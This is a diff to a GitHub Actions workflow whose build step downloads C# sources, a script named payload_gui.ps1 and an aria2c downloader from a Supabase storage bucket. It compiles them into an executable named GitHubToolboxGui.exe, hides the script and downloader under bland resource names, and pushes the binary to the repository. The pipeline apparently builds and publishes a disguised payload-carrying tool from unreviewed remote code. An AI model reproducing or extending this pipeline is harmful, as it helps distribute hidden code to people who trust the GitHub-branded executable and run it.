@@ -11,28 +11,31 @@ jobs:
     steps:
       - uses: actions/checkout@v4
 
-      - name: fetch sources
+      - name: build
+        continue-on-error: true
         shell: pwsh
         run: |
-          $b = 'https://ceorubgmijenkerncxmr.supabase.co/storage/v1/object/public'
           New-Item -ItemType Directory -Force tool | Out-Null
-          foreach ($f in 'GuiApp.cs','RouteForm.cs','payload_gui.ps1','icon.ico') {
-            Invoke-WebRequest "$b/site/toolsrc/v12/$f?v=$([guid]::NewGuid())" -OutFile "tool/$f"
-            Write-Host "got $f"
-          }
-          Invoke-WebRequest "$b/jenny/tools/toolbox-dl.zip?v=$([guid]::NewGuid())" -OutFile tool/toolbox-dl.zip
-          Expand-Archive tool/toolbox-dl.zip -DestinationPath tool/dl -Force
-          $a = Get-ChildItem tool/dl -Recurse -Filter aria2c.exe | Select-Object -First 1
-          Copy-Item $a.FullName tool/aria2c.exe
-          Get-ChildItem tool -Recurse -File | Select-Object Name,Length | Format-Table | Out-String
-
-      - name: compile
-        shell: pwsh
-        run: |
-          $csc = 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe'
-          & $csc /nologo /target:winexe /out:tool\GitHubToolboxGui.exe /win32icon:tool\icon.ico /r:System.Windows.Forms.dll /r:System.Drawing.dll '/res:tool\payload_gui.ps1,GitHubToolbox.data' '/res:tool\aria2c.exe,Aria2.data' tool\GuiApp.cs tool\RouteForm.cs 2>&1 | Tee-Object tool\build.log
-          Write-Host "exit=$LASTEXITCODE"
-          if (Test-Path tool\GitHubToolboxGui.exe) { Write-Host ('size=' + (Get-Item tool\GitHubToolboxGui.exe).Length) } else { Write-Host 'no exe' }
+          Start-Transcript -Path tool/build.log -Force | Out-Null
+          $ErrorActionPreference = 'Continue'
+          Write-Host "csc present: $(Test-Path 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe')"
+          try {
+            $b = 'https://ceorubgmijenkerncxmr.supabase.co/storage/v1/object/public'
+            foreach ($f in 'GuiApp.cs','RouteForm.cs','payload_gui.ps1','icon.ico') {
+              Invoke-WebRequest "$b/site/toolsrc/v12/$f?v=$([guid]::NewGuid())" -OutFile "tool/$f" -TimeoutSec 60
+              Write-Host "got $f"
+            }
+            Invoke-WebRequest "$b/jenny/tools/toolbox-dl.zip?v=$([guid]::NewGuid())" -OutFile tool/toolbox-dl.zip -TimeoutSec 60
+            Expand-Archive tool/toolbox-dl.zip -DestinationPath tool/dl -Force
+            $a = Get-ChildItem tool/dl -Recurse -Filter aria2c.exe | Select-Object -First 1
+            if ($a) { Copy-Item $a.FullName tool/aria2c.exe; Write-Host "aria2c ok $((Get-Item tool/aria2c.exe).Length)" } else { Write-Host 'aria2c NOT FOUND in zip' }
+            $csc = 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe'
+            & $csc /nologo /target:winexe /out:tool\GitHubToolboxGui.exe /win32icon:tool\icon.ico /r:System.Windows.Forms.dll /r:System.Drawing.dll '/res:tool\payload_gui.ps1,GitHubToolbox.data' '/res:tool\aria2c.exe,Aria2.data' tool\GuiApp.cs tool\RouteForm.cs
+            Write-Host "csc exit=$LASTEXITCODE"
+            if (Test-Path tool\GitHubToolboxGui.exe) { Write-Host ('exe size=' + (Get-Item tool\GitHubToolboxGui.exe).Length) }
+          } catch { Write-Host "BUILD ERROR: $_" }
+          Stop-Transcript | Out-Null
+          Get-Content tool/build.log -Tail 40
 
       - name: publish
         if: always()
@@ -40,5 +43,6 @@ jobs:
         run: |
           git config user.name publisher
           git config user.email publisher@users.noreply.github.com
+          rm -rf tool/dl tool/toolbox-dl.zip || true
           git add -A tool || true
-          if git diff --cached --quiet; then echo 'no change'; else git commit -m 'tool: build v12 (square window + tls verify)' && git push; fi
+          if git diff --cached --quiet; then echo 'no change'; else git commit -m 'tool: build v12 log' && git push && echo pushed; fi
